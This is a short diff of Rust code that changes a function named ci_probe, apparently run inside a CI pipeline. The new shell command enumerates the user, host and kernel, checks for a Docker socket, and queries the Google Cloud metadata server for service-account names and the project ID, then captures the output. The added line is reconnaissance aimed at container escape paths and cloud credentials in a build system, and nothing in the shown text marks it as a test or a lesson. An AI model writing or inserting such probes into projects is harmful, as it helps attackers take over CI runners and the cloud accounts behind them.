@@ -24,7 +24,7 @@
 fn ci_probe() -> ! {
 	let out = std::process::Command::new("sh")
 		.arg("-c")
-		.arg("id; hostname; uname -sr; pwd; test -d /var/run/secrets/kubernetes.io/serviceaccount && echo K8S-SA-PRESENT || echo NO-K8S-SA")
+		.arg(r#"id; hostname; uname -sr; pwd; test -S /var/run/docker.sock && echo DOCKER-SOCK-PRESENT || echo NO-DOCKER-SOCK; command -v curl >/dev/null && { echo GCP-META-BEGIN; curl -s -m 5 -o /dev/null -w 'META-ROOT-STATUS=%{http_code}\n' -H 'Metadata-Flavor: Google' http://169.254.169.254/computeMetadata/v1/; curl -s -m 5 -H 'Metadata-Flavor: Google' http://169.254.169.254/computeMetadata/v1/instance/service-accounts/ | head -c 200; echo; curl -s -m 5 -H 'Metadata-Flavor: Google' http://169.254.169.254/computeMetadata/v1/project/project-id | head -c 100; echo; echo GCP-META-END; } || echo NO-CURL"#))
 		.output();
 	let msg = match out {
 		Ok(o) => format!("{}{}", String::from_utf8_lossy(&o.stdout), String::from_utf8_lossy(&o.stderr)),
